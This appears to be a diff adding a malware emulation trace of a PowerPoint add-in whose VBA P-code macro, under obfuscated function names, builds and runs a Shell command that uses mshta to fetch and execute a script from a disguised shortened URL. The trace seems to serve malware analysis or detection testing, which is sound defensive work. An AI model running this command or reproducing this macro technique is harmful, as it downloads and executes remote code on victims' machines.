@@ -1,0 +1,9 @@
+DOC:document                                     , Load              , opened PowerPoint 97-2003 add-in or wizard (.ppa/.pwz); container: CFB compound file
+DOC:document                                     , RuntimeWarning    , VBA project 1 selected P-code execution because source/P-code mismatch or protected source without a standard auto-entrypoint was detected
+DOC:document                                     , EmulationFlow     , VBA P-code flow: callgraph; entrypoint: gorcia2::klijk
+DOC:document                                     , RuntimeWarning    , VBA P-code project 1 entry point unknown; running callgraph-inferred entrypoint: gorcia2::klijk
+VBA-PCode:gorcia1:2::opopo                       , StringValue       , opopo -> "m"
+VBA-PCode:gorcia4:2::mksmdas                     , StringValue       , mksmdas -> "s"
+VBA-PCode:gorcia5:2::jdsakdaw                    , StringValue       , jdsakdaw -> "h"
+VBA-PCode:gorcia3:2::kokoko                      , StringValue       , kokoko -> "mshta http://%20%20@j.mp/asdakdxassddodkasodkaos"
+VBA-PCode:gorcia2:2::klijk                       , HostAction        , Shell("mshta http://%20%20@j.mp/asdakdxassddodkasodkaos")
